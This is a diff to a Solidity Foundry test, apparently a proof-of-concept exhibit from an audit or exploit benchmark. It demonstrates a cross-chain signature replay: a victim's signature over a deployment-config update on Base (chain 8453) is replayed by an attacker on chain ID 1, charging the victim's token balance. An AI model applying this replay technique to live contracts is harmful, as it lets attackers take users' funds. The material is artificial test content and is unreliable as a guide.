@@ -5,58 +5,63 @@ import "./ExhibitHarness.sol";
 
 contract Exploit_391_L04_r1 is ExhibitHarness {
     function exploit() internal override {
-        address user = vm.addr(0xA11CE);
-        address attacker = address(0xBEEF);
-        uint256 cost = 100e18;
+        uint256 pk = 0xA11CE;
+        address victim = vm.addr(pk);
+        address attacker = address(0xB0B);
+        address worker = address(0xCAFE);
 
-        mockToken.mint(user, 1000e18);
-        vm.prank(user);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        uint256 updateCost = 100;
+        uint256 victimFunds = 1000;
+
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
+
+        // Simulate Base chain for the original signature.
+        vm.chainId(8453);
 
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), cost);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), updateCost);
 
-        string memory base64Proposal = "proposal";
-        string memory serverURL = "server";
+        mockToken.mint(victim, victimFunds);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        vm.prank(user);
+        bytes32 pid = bytes32(uint256(0x1234));
+        string memory proposal = "proposal";
+        string memory url = "https://example.com";
+
+        vm.prank(victim);
         bytes32 requestID = blueprint.createAgentWithToken(
-            projectId, base64Proposal, address(0), serverURL, address(mockToken)
+            pid, proposal, address(0), url, address(mockToken)
         );
 
-        vm.prank(workerAddress);
-        blueprint.submitDeploymentRequest(projectId, requestID);
+        vm.prank(worker);
+        blueprint.submitDeploymentRequest(pid, requestID);
 
-        string memory updatedConfig = "updated";
+        string memory updatedConfig = "updated-config";
         bytes32 digest = blueprint.getRequestDeploymentDigest(
-            projectId, updatedConfig, "app.crestal.network"
+            pid, updatedConfig, "app.crestal.network"
         );
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
         bytes memory sig = abi.encodePacked(r, s, v);
 
-        // Capture a valid signature on the original chain.
-        vm.prank(user);
-        blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), projectId, requestID, updatedConfig, sig
-        );
-        uint256 balBefore = mockToken.balanceOf(user);
+        uint256 balBefore = mockToken.balanceOf(victim);
 
-        // Simulate replay on another chain with a different chain ID.
-        vm.chainId(8453);
+        // Replay the Base signature on a different chain ID.
+        vm.chainId(1);
         vm.prank(attacker);
-        (bool ok,) = address(blueprint).call(
-            abi.encodeWithSignature(
-                "updateWorkerDeploymentConfigWithSig(address,bytes32,bytes32,string,bytes)",
-                address(mockToken), projectId, requestID, updatedConfig, sig
-            )
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), pid, requestID, updatedConfig, sig
         );
 
-        assertTrue(ok, "cross-chain replay failed");
-
-        uint256 balAfter = mockToken.balanceOf(user);
-        _impact("victim_loss", balBefore - balAfter);
-        _impact("cond_victim_signature", 1);
-        _impact("cond_victim_extra_approval", 1);
+        assertEq(
+            mockToken.balanceOf(victim),
+            balBefore - updateCost,
+            "cross-chain replay did not charge victim"
+        );
     }
 }
